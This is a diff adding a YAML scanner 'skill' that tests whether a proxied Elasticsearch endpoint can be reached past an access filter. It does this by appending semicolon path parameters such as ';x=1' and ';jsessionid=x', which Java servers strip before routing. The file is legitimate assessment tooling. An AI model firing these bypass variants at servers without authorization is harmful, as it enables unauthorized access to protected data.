@@ -1,0 +1,53 @@
+# A skill that runs: byp-elasticsearch-semicolon, produced by the skill compiler.
+#
+# Verdict needs the /elasticsearch baseline blocked (4xx) and a variant returning protected content, both quoted. Semicolon shapes are Java-stack specific; refuses to claim a bypass on stacks that treat semicolons as literal path.
+name: byp-elasticsearch-semicolon
+version: 1
+domain: web
+description: Probes /elasticsearch (Elasticsearch behind a proxy) with semicolon path parameters that
+  Tomcat/Jetty strip before routing while filters still see the decorated path.
+inputs:
+- name: target
+  kind: url
+  required: true
+  help: the site root, for example https://host
+- name: path
+  kind: path
+  required: false
+  default: ''
+  help: the path the server refuses, for example /admin
+steps:
+- id: baseline
+  tool: http
+  args:
+    url: '{target}{path}'
+- id: v1
+  tool: http
+  args:
+    url: '{target}{path};'
+- id: v2
+  tool: http
+  args:
+    url: '{target}{path};x=1'
+- id: v3
+  tool: http
+  args:
+    url: '{target}{path}/;x=1'
+- id: v4
+  tool: http
+  args:
+    url: '{target}{path};jsessionid=x'
+proof:
+  kind: records
+  record_kind: http
+  min: 2
+allowed_tools:
+- http
+rule:
+  kind: status_bypass
+  baseline: baseline
+  check_id: web-byp-elasticsearch-semicolon
+  severity: medium
+notes: Verdict needs the /elasticsearch baseline blocked (4xx) and a variant returning protected content,
+  both quoted. Semicolon shapes are Java-stack specific; refuses to claim a bypass on stacks that treat
+  semicolons as literal path.
